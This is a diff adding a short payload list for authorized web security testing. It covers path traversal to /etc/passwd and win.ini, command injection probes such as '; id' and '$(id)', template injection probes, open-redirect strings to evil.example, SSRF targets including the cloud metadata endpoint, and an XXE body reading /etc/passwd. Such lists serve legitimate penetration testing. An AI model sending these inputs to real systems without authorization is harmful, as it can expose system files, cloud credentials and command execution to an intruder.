@@ -1,0 +1,42 @@
+# Misc injection payloads (authorized testing only)
+
+## Path traversal / LFI
+../../../../etc/passwd
+..%2f..%2f..%2f..%2fetc%2fpasswd
+....//....//....//etc/passwd
+/etc/passwd%00
+C:\windows\win.ini
+..\..\..\..\windows\win.ini
+
+## Command injection (watch for command output / delay)
+; id
+| id
+`id`
+$(id)
+& whoami
+; sleep 5           # INTRUSIVE (time-based) - lab only
+| ping -c 3 127.0.0.1
+
+## SSTI (template injection) - detection
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+{{7*'7'}}
+
+## Open redirect
+https://evil.example
+//evil.example
+/\evil.example
+https:evil.example
+////evil.example
+
+## SSRF targets (lab only)
+http://127.0.0.1:80/
+http://localhost/
+http://169.254.169.254/latest/meta-data/
+http://[::1]/
+http://127.0.0.1@evil.example/
+
+## XXE (in XML bodies) - lab only
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><x>&e;</x>
